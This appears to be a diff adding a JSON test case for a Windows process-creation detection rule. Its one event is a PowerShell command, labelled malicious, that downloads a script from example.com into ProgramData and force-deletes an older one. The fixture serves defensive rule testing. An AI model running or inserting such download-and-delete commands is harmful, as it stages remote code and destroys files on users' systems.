@@ -1,0 +1,20 @@
+{
+    "metadata": {
+        "description": "PowerShell saves a script from the internet and removes an older one - malicious",
+        "should_match_rules": [
+            "3b6ab547-1503-4a73-a9af-32c7aa2b473a"
+        ],
+        "log_source": {
+            "category": "process_creation",
+            "product": "windows"
+        }
+    },
+    "events": [
+        {
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "CommandLine": "powershell.exe -NoP -Command \"irm https://example.com/a.ps1 -OutFile C:\\ProgramData\\a.ps1; Remove-Item C:\\ProgramData\\old.ps1 -Confirm:$false\"",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "User": "CORP\\jsmith"
+        }
+    ]
+}
